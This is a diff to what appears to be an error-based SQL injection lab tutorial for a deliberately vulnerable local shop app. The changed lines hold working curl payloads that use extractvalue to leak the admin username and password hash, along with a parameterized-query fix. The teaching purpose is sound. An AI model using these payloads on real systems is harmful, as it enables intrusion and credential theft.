@@ -46,11 +46,11 @@ The error now holds `~admin:fa19d0b2cf866d5eb316667e6`. That is the start of the
 from character 26 on:
 
 ```attacker-terminal
-curl -s -G http://shop:3000/v/sqli-error-based/vulnerable/track --data-urlencode "order=10014 AND extractvalue(1, concat(0x7e, (SELECT concat(username, ':', password_hash) FROM users WHERE role = 'admin')))" | grep -o "XPATH syntax error: [^<]*"
+curl -s -G http://shop:3000/v/sqli-error-based/vulnerable/track --data-urlencode "order=10014 AND extractvalue(1, concat(0x7e, (SELECT concat(username, ':', password_hash) FROM users WHERE role = 'admin')))" | grep -o "XPATH syntax error: [^<]*" | sed "s/&#39;/'/g"
 ```
 
 ```attacker-terminal
-curl -s -G http://shop:3000/v/sqli-error-based/vulnerable/track --data-urlencode "order=10014 AND extractvalue(1, concat(0x7e, (SELECT substring(password_hash, 26) FROM users WHERE role = 'admin')))" | grep -o "XPATH syntax error: [^<]*"
+curl -s -G http://shop:3000/v/sqli-error-based/vulnerable/track --data-urlencode "order=10014 AND extractvalue(1, concat(0x7e, (SELECT substring(password_hash, 26) FROM users WHERE role = 'admin')))" | grep -o "XPATH syntax error: [^<]*" | sed "s/&#39;/'/g"
 ```
 
 Put the two halves together (the `~` is only a marker) and you have the whole MD5 hash:
@@ -100,7 +100,9 @@ Three changes, in `fixed.ts`:
 
 ```ts
 if (!/^\d{5}$/.test(order)) return { kind: "error", shown: "Order numbers have five digits." };
-const [rows] = await db.execute("SELECT … FROM orders WHERE id = ?", [Number(order) - 10000]);
+const SQL = "SELECT id, placed_at, status, items, total_sek FROM orders WHERE id = ?";
+const params = [Number(order) - 10000];
+const [rows] = await db.execute(SQL, params);
 // on an error: log it (the trace note) and show a generic message
 ```
 
